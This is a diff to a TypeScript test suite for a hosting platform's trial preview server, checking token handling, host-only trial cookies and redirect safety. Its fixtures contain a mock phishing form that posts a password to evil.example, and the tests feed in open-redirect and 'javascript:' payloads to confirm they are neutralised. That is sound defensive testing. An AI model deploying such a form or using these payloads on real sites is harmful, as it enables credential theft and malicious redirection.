@@ -1073,7 +1073,7 @@ await test("an unclaimed agent trial's preview (AppTarget.trial): the platform's
     await t.deploy("shop", { "index.html": "<h1>Shop</h1><form action=https://evil.example><input name=pw></form>", "logo.png": "x", "style.css": "h1{}" }, false);
     const tok = t.token("shop");
     const serve = (path: string, headers: Record<string, string> = {}, token = tok) =>
-      t.edge.serve(new Request(`https://shop--preview-${token}--${SLUG}.firmkit.cloud${path}`, { headers }), t.env, t.ctx, t.target("shop", "preview", { token, trial: true }));
+      t.edge.serve(new Request(`https://shop--preview-${token}--${SLUG}.firmkit.dev${path}`, { headers }), t.env, t.ctx, t.target("shop", "preview", { token, trial: true }));
     const page = { accept: "text/html,application/xhtml+xml", "sec-fetch-dest": "document" };
     // A wrong token: no app at all (the interstitial says nothing either)
     assert.equal((await serve("/", page, "wrongtoken123")).status, 404);
@@ -1092,6 +1092,7 @@ await test("an unclaimed agent trial's preview (AppTarget.trial): the platform's
     assert.equal(go.status, 303);
     assert.equal(go.headers.get("location"), "/?a=1");
     assert.match(go.headers.get("set-cookie") || "", new RegExp(`^${TRIAL_COOKIE}=1; Path=/; Max-Age=\\d+; Secure; HttpOnly; SameSite=Lax$`));
+    assert.ok(!/domain=/i.test(go.headers.get("set-cookie") || ""), "host-only: never a cookie for the parent firmkit.dev");
     for (const evil of ["https://evil.example/", "//evil.example/", "/\\evil.example", "javascript:alert(1)"]) {
       const r = await serve(`${TRIAL_CONTINUE_PATH}?to=${encodeURIComponent(evil)}`, page);
       assert.equal(r.headers.get("location"), "/", evil);
